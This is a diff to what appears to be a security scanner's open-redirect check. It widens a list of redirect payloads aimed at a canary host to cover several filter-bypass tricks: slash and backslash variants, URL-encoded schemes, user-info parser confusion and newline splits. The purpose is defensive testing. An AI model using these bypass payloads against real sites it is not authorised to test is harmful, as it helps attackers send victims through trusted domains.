@@ -51,17 +51,35 @@ class RedirectFinding:
 
 
 def redirect_payloads() -> List[str]:
-    """Open-redirect payloads that target the canary, with common filter bypasses."""
+    """Open-redirect payloads that target the canary, with common filter bypasses.
+
+    Each form can pass a filter the canonical ``https://<canary>/`` cannot.
+    Confirmation always runs on the Location/meta/JS target the server emits,
+    not on the submitted payload, so any payload that makes the server redirect
+    with the canary host in its emitted URL confirms.
+    """
     c = CANARY
     return [
+        # Canonical
         f"https://{c}/",
-        f"//{c}/",
-        f"https:/{c}",          # missing-slash
-        f"/\\{c}",              # backslash
-        f"https://{c}%2f..",    # trailing junk
-        f"/%0a/{c}",            # newline split
-        f"https://{c}/%2e%2e",
         f"http://{c}/",
+        f"//{c}/",
+        # Missing-slash / schema confusion (open-redirect.md "Path-Based Bypasses")
+        f"https:/{c}",
+        f"https;/{c}",          # semicolon-instead-of-colon (CDN/proxy quirk)
+        f"////{c}",             # 4-slash authority
+        f"/\\{c}",              # backslash
+        f"\\/\\/{c}/",          # escaped slashes
+        f"/\\/{c}",
+        # Encoding bypasses (open-redirect.md "Encoding Bypass Techniques")
+        f"https%3A%2F%2F{c}",   # URL-encoded scheme+slashes
+        f"%2F%2F{c}%2F",        # URL-encoded leading //
+        # User-info parser confusion (special-character abuse)
+        f"https://target.example@{c}/",
+        # Trailing-junk bypasses
+        f"https://{c}%2f..",
+        f"https://{c}/%2e%2e",
+        f"/%0a/{c}",            # newline-split
     ]
 
 
